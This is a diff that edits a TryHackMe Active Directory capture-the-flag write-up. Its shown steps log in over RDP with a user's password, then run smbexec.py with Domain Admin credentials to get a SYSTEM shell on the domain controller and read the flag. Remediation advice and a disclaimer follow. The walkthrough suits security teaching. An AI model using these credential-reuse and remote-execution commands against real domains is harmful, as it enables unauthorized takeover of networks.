@@ -117,14 +117,15 @@ apt install freerdp3-x11
 xfreerdp /v:ad.thm.local /u:'jerri_lancaster' /p:'lovinlife!' /dynamic-resolution /clipboard /cert:ignore
 ```
 
-
-
-* Inside the system, inspect `C:\Scripts\syncer.ps1` to uncover hardcoded credentials for the Domain Admin `SANFORD_DAUGHERTY` (`RESET_ASAP123`).
-* Finally, use `smbexec.py` to obtain an administrative shell on the Domain Controller and retrieve the root flag:
-
+* Finally, use `smbexec.py` with the compromised Domain Admin credentials to obtain a `SYSTEM` shell on the Domain Controller and read the root flag:
 ```bash
-smbexec.py thm.local/SANFORD_DAUGHERTY:'RESET_ASAP123'@<TARGET_IP>
+smbexec.py 'THM.LOCAL/SANFORD_DAUGHERTY:RESET_ASAP123@ad.thm.local'
 ```
+```cmd
+type C:\Users\Administrator\Desktop\flag.txt.txt
+```
+
+
 
 ---
 
@@ -140,4 +141,19 @@ smbexec.py thm.local/SANFORD_DAUGHERTY:'RESET_ASAP123'@<TARGET_IP>
 * **Disable Guest & Anonymous Access:** Restrict anonymous LDAP binds and disable SMB Guest authentication across the domain.
 * **Enforce Strong Password Policies:** Use complex, unique passwords for service accounts and prevent password reuse across multiple domain users.
 * **Eliminate Hardcoded Credentials:** Remove plaintext passwords from scripts and configuration files, opting for secure credential managers or Managed Service Accounts (gMSA).
+
+
+
+
+## ⚠️ Disclaimer
+> This write-up is documented strictly for educational purposes and authorized security research within the TryHackMe lab environment.
+
+
+
+
+
+
+
+
+
 
